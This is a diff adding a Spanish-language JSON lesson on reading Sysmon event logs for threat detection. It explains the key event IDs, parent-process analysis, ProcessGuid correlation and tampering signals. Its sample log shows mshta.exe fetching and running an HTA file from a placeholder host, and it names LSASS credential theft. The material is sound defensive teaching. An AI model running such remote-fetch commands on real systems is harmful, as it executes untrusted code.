@@ -1,0 +1,12 @@
+{
+ "lesson": "```flow\nProceso creado (1) -> Conexión (3) -> Archivo creado (11) -> Registro modificado (13)\n```\n\n| ID | Registra | Pregunta que responde |\n|---|---|---|\n| 1 | Proceso, línea de comandos, hash y padre | ¿Quién lanzó qué? |\n| 3 | Conexión de red con su proceso | ¿Con quién habló? |\n| 7 | DLL cargada | ¿Qué código metió dentro? |\n| 8 | Hilo creado en otro proceso | ¿Hay inyección? |\n| 11 | Archivo creado o sobrescrito | ¿Qué dejó en disco? |\n| 13 | Valor de registro escrito | ¿Arrancará solo? |\n\n- La **configuración** decide qué se guarda: sin ella, los eventos 3 y 7 vienen desactivados.\n- `-enc` en PowerShell lleva texto UTF-16LE en Base64: decodifícalo, no lo ejecutes.\n\n```text\nEvent ID: 1   UtcTime: 2026-05-12 10:41:07\nImage:             C:\\Windows\\System32\\mshta.exe\nCommandLine:       mshta.exe http://avisos.example/n.hta\nParentImage:       C:\\Program Files\\Lector\\lector.exe\nUser:              LAB\\paula\nHashes:            SHA256=4B1D…9E\nLectura: un lector de documentos no debería abrir una web con mshta\n```\n\n> [!warning] Error típico: mirar solo el nombre del programa. PowerShell es legítimo; lo sospechoso está en quién lo lanzó (ParentImage) y con qué órdenes (CommandLine).",
+ "deep": [
+  "Une eventos por ProcessGuid, no por ProcessId: Windows reutiliza los PID y podrías mezclar dos procesos distintos.",
+  "UtcTime va en UTC, mientras que el Visor de eventos muestra la hora local. En una cronología con varias fuentes, ese desfase es un fallo clásico.",
+  "En la configuración, onmatch=\"include\" guarda solo lo que coincide y \"exclude\" guarda todo salvo eso. Si ambos coinciden, gana la exclusión.",
+  "Un atacante con permisos de administrador puede parar Sysmon o cambiar su configuración. Vigila los eventos 4 (estado del servicio) y 16 (cambio de configuración).",
+  "El evento 10 (acceso a otro proceso) es la base para detectar robo de credenciales de LSASS, pero hace mucho ruido sin filtros y muchas configuraciones públicas no lo recogen.",
+  "Sysmon registra, no bloquea ni avisa salvo en los eventos de bloqueo configurables. Sin SIEM que lo recoja, solo es un registro local."
+ ],
+ "nota": ""
+}
